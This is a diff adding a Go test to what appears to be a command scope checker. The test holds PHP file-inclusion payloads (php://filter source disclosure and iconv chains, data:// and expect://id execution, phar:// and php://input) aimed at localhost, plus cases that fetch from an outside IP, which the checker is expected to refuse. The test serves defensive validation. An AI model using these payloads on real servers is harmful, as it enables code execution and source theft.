@@ -194,3 +194,26 @@ func TestARecordTypeIsNoHost(t *testing.T) {
 		}
 	}
 }
+
+// PHP's own wrappers name no host: a file inclusion is tested with them. What stands inside one is still checked.
+func TestPHPWrappersNameNoHost(t *testing.T) {
+	sc, _ := Parse("127.0.0.1")
+	for _, c := range []string{
+		`curl 'http://127.0.0.1/?page=php://filter/convert.base64-encode/resource=index'`,
+		`curl -H 'Content-Dir: php://filter/convert.iconv.UTF8.CSISO2022KR/resource=php://temp' http://127.0.0.1/x.php`,
+		`curl -G http://127.0.0.1/ --data-urlencode 'page=data://text/plain;base64,PD9waHA=' --data-urlencode 'b=expect://id'`,
+		`python3 -c "u='php://input'; v='phar://uploads/a.jpg/x'"`,
+	} {
+		if err := sc.CheckCommand(c); err != nil {
+			t.Errorf("%s: %v", c, err)
+		}
+	}
+	for _, c := range []string{
+		`curl -H 'Content-Dir: php://filter/resource=http://198.51.100.7/x' http://127.0.0.1/x.php`,
+		`curl http://filter/`, `curl phpx://filter/`, `php -r 'echo file_get_contents("compress.zlib://http://198.51.100.7/a.gz");'`,
+	} {
+		if sc.CheckCommand(c) == nil {
+			t.Errorf("not refused: %s", c)
+		}
+	}
+}
